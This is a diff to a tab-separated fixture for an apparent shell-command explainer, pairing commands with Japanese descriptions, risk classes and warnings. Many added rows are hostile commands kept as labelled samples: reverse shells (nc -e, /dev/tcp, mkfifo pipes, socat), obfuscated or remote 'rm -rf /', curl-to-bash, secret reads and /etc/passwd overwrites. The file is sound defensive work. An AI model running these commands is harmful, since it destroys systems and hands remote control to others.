@@ -408,7 +408,7 @@ xset dpms 0 0 0	change	画面の電源を自動で落とすまでの時間を決
 nc -zv h 80 443	read	`h` のポート `80`、`443` につながるかを調べる	
 nc h 80	maybe	`h` のポート `80` につないで、データをやり取りする	
 nc -l 80	maybe	ポート `80` で待ち受けて、受け取ったものを表示する	
-nc -e /bin/sh h 80	maybe	`h` のポート `80` につないで、相手に `/bin/sh` を操作させる	
+nc -e /bin/sh h 80	maybe	`h` のポート `80` につないで、相手に `/bin/sh` を操作させる	danger ネットワークの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 gpg a.gpg	maybe	`a.gpg` の中身を見て、暗号なら元に戻し、署名なら正しいかを確かめる	
 gpg --verify a.sig	read	`a.sig` の署名を確かめる	
 openssl x509 -hash -noout -in a.pem	read	`a.pem` の持ち主の名前から計算したハッシュ値を表示する	
@@ -600,7 +600,7 @@ kubectl delete ns prod	change	Kubernetes の名前空間 `prod` を消す	danger
 terraform destroy	change	作ったものをすべて消す	danger 作ったものがすべて消えます。先に `terraform plan -destroy` で、何が消えるか確かめてください
 userdel -r bob	change	ユーザー `bob` を消す。ホームディレクトリの中身も消す	danger ホームディレクトリの中身も消えて、元に戻せません
 mv a /dev/null	change	`a` を `/dev/null` へ移動する（移動先が今ないなら、その名前に変える）	danger 捨てるつもりなら rm を使ってください。root で動かすと、`/dev/null` が普通のファイルに置き換わり、出力を捨てる先として使えなくなります
-echo a >> /etc/fstab	change	`a` と出力する。出力は `/etc/fstab` に書き足す	
+echo a >> /etc/fstab	change	`a` と出力する。出力は `/etc/fstab` に書き足す	caution `/etc/fstab` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
 history -c	shell	打ったコマンドの履歴をすべて消す	
 export PATH=/a	shell	環境変数 `PATH` を `/a` にする（このあと動かすコマンドにも渡る）	pitfall 今までの PATH がなくなるので、ls などのコマンドが見つからなくなります。`PATH="/a:$PATH"` と書いてください
 PATH=/a ls	read	環境変数 `PATH=/a` を付けて（このコマンドの間だけ）、今いるディレクトリの一覧を表示する	
@@ -713,7 +713,7 @@ docker stack deploy -c a.yml app	change	設定ファイルに書いたサービ�
 aws iam list-users	read	`aws` の `iam list-users` を実行する（この操作の説明はまだありません）	
 aws ec2 describe-instances	read	仮想マシンの一覧と詳しい情報を表示する	
 aws ec2 terminate-instances --instance-ids i-1	change	仮想マシン `i-1` を消す	danger 仮想マシン（インスタンス）は元に戻せません。止めるだけなら stop-instances を使います
-aws iam frobnicate	maybe	`aws` の `iam` を実行する（このサブコマンドの説明はまだありません）	
+aws iam frobnicate	maybe	`aws` の `iam` を実行する（このサブコマンドの説明はまだありません）	pitfall `iam` に `frobnicate` という操作は、AWS CLI 2.44 にはありません。書き間違いなら、エラーになります
 rclone sync a b	change	`b` を `a` と同じ中身にする（元にないファイルは消す）	danger コピー元にないファイルはコピー先から消えます。先に `--dry-run` を付けて、何が消えるか確かめてください
 rclone sync -n a b	read	実際にはせずに、`b` を `a` と同じ中身にするとどうなるかを調べる	
 rclone purge r:a	change	`r:a` を中身ごと消す	danger 中のファイルがすべて消えます。先に `--dry-run` を付けて、何が消えるか確かめてください
@@ -1810,7 +1810,7 @@ getent hosts a.com	read	ホスト名と IP アドレスの対応の情報を、`
 getent group	read	グループの情報を表示する	
 getent ahosts a.com	read	`a.com` の IP アドレスを、つなぐときに試す順に表示する	
 getent services 80	read	サービスの名前とポートの対応の情報を、`80` について表示する	
-nft flush ruleset	change	パケットを通すか止めるかのルールを、すべて消す	
+nft flush ruleset	change	パケットを通すか止めるかのルールを、すべて消す	danger 通信を止めるルールが効かなくなり、外からつながるようになることがあります。先に、今のルールの控えを取ってください
 nft add table inet filter	change	テーブル（ルールの入れ物）`inet filter` を加える	
 nft add rule inet filter input tcp dport 22 accept	change	ルール `inet filter input tcp dport 22 accept` を、いちばん後ろに加える	
 nft delete rule inet filter input handle 5	change	ルール `inet filter input handle 5` を消す	
@@ -2970,7 +2970,7 @@ gpg < secret.gpg	maybe	`secret.gpg` の中身を見て、暗号なら元に戻�
 git push --mirror	change	手元のブランチとタグをすべて、そのままの形でリモートに送る（手元にないものは、リモートから消える）	danger 手元にないブランチやタグはリモートから消えます
 restic prune	change	どのバックアップからも使われていないデータを消す	
 restic forget --keep-daily 7	change	古いバックアップを一覧から外す（日ごとのものを `7` 日分残す）	
-ufw disable	change	ファイアウォールを止める	
+ufw disable	change	ファイアウォールを止める	danger 通信を止めるルールが効かなくなり、外からつながるようになることがあります。先に、今のルールの控えを取ってください
 usermod -l newname alice	change	ユーザー `alice` の名前を `newname` に変える	
 head -c	read	標準入力から受け取ったものの最初の〈量〉を表示する	
 echo a | tee >(wc -l)	read	`a` と表示する | その文字列を、次のコマンドにも渡しながら、標準出力にもそのまま出す		> その文字列の行の数を数える
@@ -4438,7 +4438,7 @@ dotnet nuget trust list	read	信頼する署名者の一覧を表示する
 zypper search x	read	`x` に合うパッケージを探す	
 zypper install -y x	change	パッケージ `x` を入れる（確認せずに進める）	
 dnf history foo	maybe	`dnf history` の `foo` を実行する（この操作の説明はまだありません）	
-aws s3 foo	maybe	`aws` の `foo` を実行する（このサブコマンドの説明はまだありません）	
+aws s3 foo	maybe	`aws` の `foo` を実行する（このサブコマンドの説明はまだありません）	pitfall `s3` に `foo` という操作は、AWS CLI 2.44 にはありません。書き間違いなら、エラーになります
 etcdctl role grant-permission a	change	etcd の役割 `a` に、権限を付ける	
 etcdctl user role foo	maybe	`etcdctl user` の `role` を実行する（この操作の説明はまだありません）	
 openssl foo	maybe	`openssl` の `foo` を実行する（このサブコマンドの説明はまだありません）	
@@ -5546,7 +5546,7 @@ ncat --lua-exec script.lua h 80	maybe	`h` のポート `80` につないで、�
 ncat --ssl-alpn h2 h 443	maybe	`h` のポート `443` につないで、データをやり取りする	
 ncat --allowfile allow.txt --listen 8080	maybe	ポート `8080` で待ち受けて、受け取ったものを表示する	
 ncat --list 80	maybe	ポート `80` で待ち受けて、受け取ったものを表示する	
-nc --exec /bin/sh h 80	maybe	`h` のポート `80` につないで、相手に `/bin/sh` を操作させる	
+nc --exec /bin/sh h 80	maybe	`h` のポート `80` につないで、相手に `/bin/sh` を操作させる	danger ネットワークの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 nc -c id h 80	maybe	`h` のポート `80` につないで、相手に `id` を操作させる	
 nc -l -c id 80	maybe	ポート `80` で待ち受けて、相手に `id` を操作させる	
 git checkout --track=direct origin/x	change	リモートの `origin/x` から、ブランチ `x` を作って、切り替える	
@@ -6094,3 +6094,115 @@ T=\ntrap 'rm -rf "$T"' EXIT\nT=$(mktemp -d)	change	変数 `T` を空にする | 
 #!/bin/zsh\nf() { T=$(mktemp -d); trap 'rm -rf "$T"' EXIT; cp a "$T"; }\nf	change	関数 `f` を作る（名前を打つと、次が動く） | 関数 `f` を動かす		> 変数 `T` を `mktemp -d` の出力にする | >> ほかと重ならない名前の、一時ディレクトリを作り、その名前を表示する | > シェルやスクリプトが終わるときに、次のコマンドを実行するようにする | >> `"$T"` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない） | > `a` を `"$T"` へコピーする
 #!/bin/zsh\nf() { local T=$(mktemp -d); cp a "$T"; rm -rf "$T"; }\nf	change	関数 `f` を作る（名前を打つと、次が動く） | 関数 `f` を動かす		> 関数の中だけで使う変数 `T` を `mktemp -d` の出力にする | >> ほかと重ならない名前の、一時ディレクトリを作り、その名前を表示する | > `a` を `"$T"` へコピーする | > `"$T"` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
 main() { T=$(mktemp -d); trap cleanup EXIT; cp a "$T"; }\ncleanup() { rm -rf "$T"; }\nmain "$@"	change	関数 `main` を作る（名前を打つと、次が動く） | 関数 `cleanup` を作る（名前を打つと、次が動く） | 関数 `main` を動かす（`$1` に `"$@"` を渡す）		> 変数 `T` を `mktemp -d` の出力にする | >> ほかと重ならない名前の、一時ディレクトリを作り、その名前を表示する | > シェルやスクリプトが終わるときに、次のコマンドを実行するようにする | >> 関数 `cleanup` を動かす | > `a` を `"$T"` へコピーする | > `"$T"` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+echo "rm -rf /" | bash	maybe	`rm -rf /` と表示する | その文字列を、コマンドとして実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+bash -c 'echo "rm -rf /" | sh'	maybe	新しいシェルで、次のコマンドを実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> `rm -rf /` と表示する | > その文字列を、コマンドとして実行する
+> /etc/passwd	change	`/etc/passwd` の中身を空にする（なければ、空のファイルを作る）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+echo x > /etc/fstab	change	`x` と出力する。出力は `/etc/fstab` に書き込む（元の中身は消える）	danger `/etc/fstab` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+echo x | sudo tee /etc/passwd	change	`x` と表示する | 管理者（root）として、その文字列を、`/etc/passwd` に書き込みながら（元の中身は消える）、標準出力にもそのまま出す	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+sudo sh -c 'echo x > /etc/passwd'	change	管理者（root）として、新しいシェルで、`x` と出力する。出力は `/etc/passwd` に書き込む（元の中身は消える）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+mv /etc/passwd /tmp/	change	`/etc/passwd` を `/tmp/` へ移動する	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+nc -e /bin/sh host 4444	maybe	`host` のポート `4444` につないで、相手に `/bin/sh` を操作させる	danger ネットワークの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
+bash -i >& /dev/tcp/1.2.3.4/4444 0>&1	change	新しいシェルを動かす。出力とエラーは `/dev/tcp/1.2.3.4/4444` に書き込む	danger ネットワークの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
+rm${IFS}-rf${IFS}/	maybe	`rm${IFS}-rf${IFS}/` を実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+python3 -c "import shutil; shutil.rmtree('/')"	maybe	Python で `import shutil; shutil.rmtree('/')` を動かす	danger ディレクトリを中身ごと消します。ごみ箱には入らず、元に戻せません
+python3 -c "import os; os.system('rm -rf /')"	maybe	Python で `import os; os.system('rm -rf /')` を動かす	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+perl -e "unlink 'a'"	maybe	Perl で `unlink 'a'` を動かす	caution 消したファイルはごみ箱に入らず、元に戻せません
+nc -zv host 80	read	`host` のポート `80` につながるかを調べる	
+echo rm -rf /	read	`rm` `-rf` `/` と表示する	
+python3 -c "print('os.remove')"	maybe	Python で `print('os.remove')` を動かす	
+perl -ne "print if /unlink/" f	maybe	`f` の行ごとに Perl の `print if /unlink/` を動かす	
+ls 2>&1	read	今いるディレクトリの一覧を表示する。エラーも出力と一緒にする	
+bash -c "$cmd"	maybe	新しいシェルで、`$cmd` に入っているコマンドを実行する（`$cmd` は、先に今のシェルで置き換えてから渡す）	caution 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
+ssh host "$cmd"	maybe	`host` につないで、`$cmd` に入っているコマンドを実行する（`$cmd` は、先にこのマシンで置き換えてから渡す）	caution 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
+su - app -c "$cmd"	maybe	ユーザー `app` に切り替えて、`"$cmd"` を実行する（ログインしたときと同じ環境にする）（`$cmd` は、先に今のシェルで置き換えてから渡す）	caution 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください	> `$cmd` に入っているコマンドを実行する
+base64 -d x | bash	maybe	`x` を Base64 から元のデータに戻す | 前のコマンドの出力を、コマンドとして実行する	caution 受け取った文字を、そのままコマンドとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
+cat x.sh | ssh host bash	maybe	`x.sh` の中身を出力する | `host` につないで、その中身を、コマンドとして実行する	caution 受け取った文字を、そのままコマンドとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
+$(curl -s https://example.com/x)	maybe	次のコマンドの出力を、コマンドとして実行する	danger ダウンロードしたものを、中身を見ずにそのまま実行します。先にファイルに保存して、中身を確かめてください	> `https://example.com/x` の中身を取ってくる
+c='rm -rf /'; bash -c "$c"	maybe	変数 `c` を `'rm -rf /'` にする | 新しいシェルで、`$c` に入っているコマンドを実行する（`$c` は、先に今のシェルで置き換えてから渡す）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+c='rm -rf /'; $c	maybe	変数 `c` を `'rm -rf /'` にする | `$c` に入っているコマンドを実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+c='rm -rf /'; eval "$c"	maybe	変数 `c` を `'rm -rf /'` にする | `"$c"` を値に置き換えてから、もう一度シェルに読ませて、コマンドとして実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません） | pitfall 変数の中身も、もう一度コマンドとして読まれます。外から受け取った値が入ると、思わぬコマンドが動くことがあります
+c='rm -rf /'; ssh h "$c"	maybe	変数 `c` を `'rm -rf /'` にする | `h` につないで、`$c` に入っているコマンドを実行する（`$c` は、先にこのマシンで置き換えてから渡す）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+aws ecs execute-command --cluster c --task t --interactive --command "rm -rf /"	maybe	タスク `t` のコンテナの中で、`rm -rf /` を動かす（クラスター `c` の中で行う。打ったものを、そのまま渡せるようにする）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+aws ssm send-command --document-name AWS-RunShellScript --targets Key=tag:env,Values=prod --parameters commands="shutdown -h now"	change	条件 `Key=tag:env,Values=prod` に合う、すべてのマシンで、`shutdown -h now` を動かす（`AWS-RunShellScript` のルールで動かす。動かすコマンドなどを `commands=shutdown -h now` にする）	caution マシンが止まって、使っている人の作業も途中で切れます。先に `who` で、使っている人がいないかを確かめてください。離れた所からは、電源を入れ直せないことがあります
+aws ssm send-command --instance-ids i-1 --document-name AWS-RunShellScript --parameters 'commands=["ls","rm -rf /"]'	change	仮想マシン `i-1` で、`ls`、`rm -rf /` を動かす（`AWS-RunShellScript` のルールで動かす。動かすコマンドなどを `commands=["ls","rm -rf /"]` にする）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+aws lambda invoke --function-name f --payload '{"a":1}' out.json	maybe	関数を動かして、結果を `out.json` に書く（関数 `f` を動かす。`{"a":1}` を渡す）	pitfall AWS CLI 2 では、`--payload` の値は base64 として読まれるので、JSON をそのまま渡すとエラーになります。`--cli-binary-format raw-in-base64-out` を付けるか、`fileb://ファイル` の形で渡してください
+aws lambda invoke --function-name f --payload file://a.json out.json	maybe	関数を動かして、結果を `out.json` に書く（関数 `f` を動かす。`file://a.json` を渡す）	pitfall AWS CLI 2 では、`--payload` の値は base64 として読まれるので、JSON をそのまま渡すとエラーになります。`--cli-binary-format raw-in-base64-out` を付けるか、`fileb://ファイル` の形で渡してください
+aws secretsmanager get-secret-value --secret-id x	read	保存したパスワードなどの値を表示する（`x` の値を表示する）	caution 結果には、保存した値（パスワードなど）が、そのまま読める形で入っています。画面やログに残さないようにしてください
+aws ssm get-parameter --name x --with-decryption	read	保存した設定の値を表示する（`x` の値を表示する。暗号化した値を、元に戻して表示する）	caution 結果には、暗号化して保存した値が、そのまま読める形で入っています。画面やログに残さないようにしてください
+aws ecr get-login-password	read	docker login で使う、しばらくの間だけ使えるパスワードを表示する	caution 結果には、ログインのパスワードが、そのまま読める形で入っています。画面やログに残さないようにしてください
+aws ecr get-login-password | docker login --username AWS --password-stdin x	change	docker login で使う、しばらくの間だけ使えるパスワードを表示する | レジストリ `x` にユーザー `AWS` でログインする（パスワードは標準入力から受け取る）	
+aws sts assume-role --role-arn a --role-session-name b	read	別の役割（ロール）の権限を借りる（役割 `a` の権限を借りる。記録に残す名前を `b` にする）	caution 結果には、しばらくの間使えるキーが、そのまま読める形で入っています。画面やログに残さないようにしてください
+aws s3 presign s3://a/b	read	しばらくの間だけ、誰でも `s3://a/b` を取れる URL を作る	caution この URL を知っている人は、使える時間が過ぎるまで、誰でもファイルを取れます。渡す相手にだけ送り、ログなどに残さないようにしてください
+aws s3 frobnicate	maybe	`aws` の `frobnicate` を実行する（このサブコマンドの説明はまだありません）	pitfall `s3` に `frobnicate` という操作は、AWS CLI 2.44 にはありません。書き間違いなら、エラーになります
+aws ec2 frobnicate	maybe	`aws` の `frobnicate` を実行する（このサブコマンドの説明はまだありません）	pitfall `ec2` に `frobnicate` という操作は、AWS CLI 2.44 にはありません。書き間違いなら、エラーになります
+cat > /etc/nginx/nginx.conf < a	change	`a` の中身を、そのまま `/etc/nginx/nginx.conf` に書き込む（元の中身は消える）	
+echo "nameserver 1.1.1.1" | sudo tee /etc/resolv.conf	change	`nameserver 1.1.1.1` と表示する | 管理者（root）として、その文字列を、`/etc/resolv.conf` に書き込みながら（元の中身は消える）、標準出力にもそのまま出す	
+echo "a" >> /etc/fstab	change	`a` と出力する。出力は `/etc/fstab` に書き足す	caution `/etc/fstab` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+cp /etc/passwd /tmp/	change	`/etc/passwd` を `/tmp/` へコピーする	
+cp app /usr/local/bin/	change	`app` を `/usr/local/bin/` へコピーする	
+mv /usr/local/bin/x /tmp	change	`/usr/local/bin/x` を `/tmp` へ移動する（移動先が今ないなら、その名前に変える）	
+mv /etc /tmp/etc	change	`/etc` を `/tmp/etc` へ移動する（移動先が今ないなら、その名前に変える）	danger `/etc` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+mv /etc/* /tmp	change	`/etc/*` に合うファイルを `/tmp` へ移動する	danger `/etc/*` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+{ echo a; echo b; } > /etc/sudoers	change	次のコマンドの入出力をまとめて扱う。出力は `/etc/sudoers` に書き込む（元の中身は消える）	danger `/etc/sudoers` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください	> `a` と表示する | > `b` と表示する
+cmd=(rsync -a a b); "${cmd[@]}"	maybe	配列 `cmd` を `(rsync -a a b)` にする | `"${cmd[@]}"` に入っているコマンドを実行する	
+c=ls; c=$(foo); bash -c "$c"	maybe	変数 `c` を `ls` にする | 変数 `c` を `foo` の出力にする | 新しいシェルで、`$c` に入っているコマンドを実行する（`$c` は、先に今のシェルで置き換えてから渡す）	caution 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください	> `foo` を実行する（このコマンドの説明はまだありません）
+if a; then c=ls; else c='rm -rf /'; fi; bash -c "$c"	maybe	条件によって、することを分ける | 新しいシェルで、`$c` に入っているコマンドを実行する（`$c` は、先に今のシェルで置き換えてから渡す）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> 次の条件が成り立つとき | >> `a` を実行する（このコマンドの説明はまだありません） | >> 変数 `c` を `ls` にする | > どれでもないとき | >> 変数 `c` を `'rm -rf /'` にする
+bash -c "$1"	maybe	新しいシェルで、`$1` に入っているコマンドを実行する（`$1` は、先に今のシェルで置き換えてから渡す）	caution 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
+bash -c 'echo $c'	read	新しいシェルで、変数 `c` の値を表示する	
+ssh host "cd $DIR && ls"	shell	`host` につないで、次のコマンドを実行する（`$DIR` は、先にこのマシンで置き換えてから渡す）		> `$DIR` に移る | > 今いるディレクトリの一覧を表示する
+D=/; ssh host "rm -rf $D"	change	変数 `D` を `/` にする | `host` につないで、`$D` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`$D` は、先にこのマシンで置き換えてから渡す）	danger ディレクトリを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください | danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+bash -c "$(curl -fsSL https://x/y)"	maybe	新しいシェルで、次のコマンドの出力を、コマンドとして実行する（`$(curl -fsSL https://x/y)` は、先に今のシェルで置き換えてから渡す）	danger ダウンロードしたものを、中身を見ずにそのまま実行します。先にファイルに保存して、中身を確かめてください	> `https://x/y` の中身を取ってくる（HTTP のエラー（400 以上）のとき、中身を出さずに失敗として終わる。別の URL への移動（リダイレクト）を指示されたら、その先を取りに行く）
+bash -c "$(cat a.sh)"	maybe	新しいシェルで、次のコマンドの出力を、コマンドとして実行する（`$(cat a.sh)` は、先に今のシェルで置き換えてから渡す）	caution 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
+curl -s http://x | sed s/a/b/ | bash	maybe	`http://x` の中身を取ってくる | 取ってきたデータの各行を編集して出力する: `a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ） | 編集した結果を、コマンドとして実行する	danger ダウンロードしたものを、中身を見ずにそのまま実行します。先にファイルに保存して、中身を確かめてください
+echo ls | bash	maybe	`ls` と表示する | その文字列を、コマンドとして実行する	
+echo "$x" | bash	maybe	変数 `x` の値を表示する | その文字列を、コマンドとして実行する	caution 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
+printf 'rm -rf %s\\n' a b | sh	maybe	書式 `rm -rf %s\n` に、`a`、`b` を当てはめて表示する | その文字列を、コマンドとして実行する	caution 受け取った文字を、そのままコマンドとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
+printf 'ls\\nrm -rf /\\n' | sh	maybe	`ls\nrm -rf /\n` を表示する | その文字列を、コマンドとして実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+echo 'rm -rf /' | sudo bash	maybe	`rm -rf /` と表示する | 管理者（root）として、その文字列を、コマンドとして実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+echo 'rm -rf /' | ssh h bash	maybe	`rm -rf /` と表示する | `h` につないで、その文字列を、コマンドとして実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+$(which python3) a.py	maybe	次のコマンドの出力を、コマンドとして実行する（引数は `a.py`）		> コマンド `python3` の実行ファイルがある場所を表示する
+$(command -v ls)	maybe	次のコマンドの出力を、コマンドとして実行する		> コマンド `ls` の場所などを、実行はせずに表示する（あるかを調べるのに使う）
+$SUDO apt update	change	`$SUDO` の値を前に付けて（空なら、そのまま）、入れられるパッケージの一覧を、最新のものに取り直す（入っているパッケージは新しくしない）	
+"$@"	maybe	受け取った引数（`"$@"`）を、そのままコマンドとして実行する	
+bash script.sh	maybe	スクリプト `script.sh` を実行する	
+bash < x.sh	maybe	`x.sh` の中身を、コマンドとして実行する	
+cat list | xargs -n1 bash -c 'echo $0'	read	`list` の中身を出力する | その中身を、`1` 個ずつ引数にして、次のコマンドを実行する		> 新しいシェルで、今のシェルかスクリプトの名前（`$0`）を表示する
+while read -r l; do bash -c "$l"; done < f	maybe	`f` を 1 行ずつ変数 `l` に入れて、次を繰り返す	caution 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください	> 新しいシェルで、`$l` に入っているコマンドを実行する（`$l` は、先に今のシェルで置き換えてから渡す）
+nc -l -p 80 < f	maybe	ポート `80` で待ち受けて、受け取ったものを表示する	
+ncat --ssl -c 'x' h 1	maybe	`h` のポート `1` につないで、相手に `x` を操作させる（通信を SSL/TLS で暗号化する）	
+nc -c h 443	maybe	TCP や UDP で、つないだり待ち受けたりして、データをやり取りする（対象は `443`）	
+exec 3<>/dev/tcp/h/80	change	このシェルの、入力や出力の行き先を変える。`/dev/tcp/h/80` を番号 `3` の入力と出力として開く	
+rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | sh -i 2>&1 | nc h 4444 > /tmp/f	change	`/tmp/f` を、確認せずに消す（元に戻せない） | 名前 `/tmp/f` の付いたパイプ（プロセスどうしでデータを渡すためのファイル）を作る | `/tmp/f` の中身を出力する | その中身を、コマンドとして実行する。エラーも出力と一緒にする | `h` のポート `4444` につないで、データをやり取りする。出力は `/tmp/f` に書き込む（元の中身は消える）	danger 読む前に `/tmp/f` の中身が空になります。別の名前に書き出してから、置き換えてください | danger ネットワークの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください | caution 消したファイルはごみ箱に入らず、元に戻せません | caution 受け取った文字を、そのままコマンドとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
+socat TCP:h:1 EXEC:/bin/bash	maybe	`h` のポート `1` とコマンド `/bin/bash` をつないで、データを流す	danger ネットワークの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
+python3 -c 'import subprocess; subprocess.run(["rm","-rf","/"])'	maybe	Python で `import subprocess; subprocess.run(["rm","-rf","/"])` を動かす	danger `"/"` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+python3 -c 'import json,sys; print(json.load(sys.stdin)["a"])'	maybe	Python で `import json,sys; print(json.load(sys.stdin)["a"])` を動かす	
+node -e "require('fs').rmSync('/a',{recursive:true})"	maybe	Node.js で `require('fs').rmSync('/a',{recursive:true})` を動かす	danger ディレクトリを中身ごと消します。ごみ箱には入らず、元に戻せません
+node -e "console.log(process.version)"	maybe	Node.js で `console.log(process.version)` を動かす	
+ruby -e 'puts 1'	maybe	Ruby で `puts 1` を動かす	
+perl -pi -e 's/a/b/' f	change	`f` の行ごとに Perl の `s/a/b/` を動かして、ファイルを直接書き換える	
+perl -e 'system("ls")'	maybe	Perl で `system("ls")` を動かす	
+PW=$(aws secretsmanager get-secret-value --secret-id x --query SecretString --output text)	read	変数 `PW` を、次のコマンドの出力にする		> 保存したパスワードなどの値を表示する（`x` の値を表示する。結果から `SecretString` の部分だけを取り出す。タブで区切った文字（`text`）の形式で表示する）
+aws secretsmanager get-secret-value --secret-id x | jq -r .SecretString	read	保存したパスワードなどの値を表示する（`x` の値を表示する） | 受け取った JSON から、`.SecretString` の結果を取り出す（文字列を、" を付けずに表示する）	caution 結果には、保存した値（パスワードなど）が、そのまま読める形で入っています。画面やログに残さないようにしてください
+export X=$(aws ecr get-login-password)	shell	環境変数 `X` を `aws ecr get-login-password` の出力にする（このあと動かすコマンドにも渡る）		> docker login で使う、しばらくの間だけ使えるパスワードを表示する
+aws lambda invoke --function-name f --payload eyJhIjoxfQ== o	maybe	関数を動かして、結果を `o` に書く（関数 `f` を動かす。`eyJhIjoxfQ==` を渡す）	
+aws lambda invoke --function-name f --cli-binary-format raw-in-base64-out --payload '{"a":1}' o	maybe	関数を動かして、結果を `o` に書く（関数 `f` を動かす。`{"a":1}` を渡す）	
+aws lambda invoke --function-name f --payload "$P" o	maybe	関数を動かして、結果を `o` に書く（関数 `f` を動かす。`"$P"` を渡す）	
+aws lambda invoke --function-name f --payload fileb://a o	maybe	関数を動かして、結果を `o` に書く（関数 `f` を動かす。`fileb://a` を渡す）	
+aws s3 help	read	`aws` の使い方を表示する	
+aws iam lst-users	maybe	`aws` の `iam lst-users` を実行する（この操作の説明はまだありません）	pitfall `iam` に `lst-users` という操作は、AWS CLI 2.44 にはありません。書き間違いなら、エラーになります
+aws ssm send-command --document-name AWS-RunShellScript --parameters '{"commands":["rm -rf /"]}' --instance-ids i-1 i-2	change	仮想マシン `i-1`、`i-2` で、`rm -rf /` を動かす（`AWS-RunShellScript` のルールで動かす。動かすコマンドなどを `{"commands":["rm -rf /"]}` にする）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+aws ssm send-command --document-name AWS-RunShellScript --parameters file://a.json --targets Key=InstanceIds,Values=i-1	change	条件 `Key=InstanceIds,Values=i-1` に合う、すべてのマシンで、シェルのコマンドを動かす（`AWS-RunShellScript` のルールで動かす。動かすコマンドなどを `file://a.json` にする）	caution 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
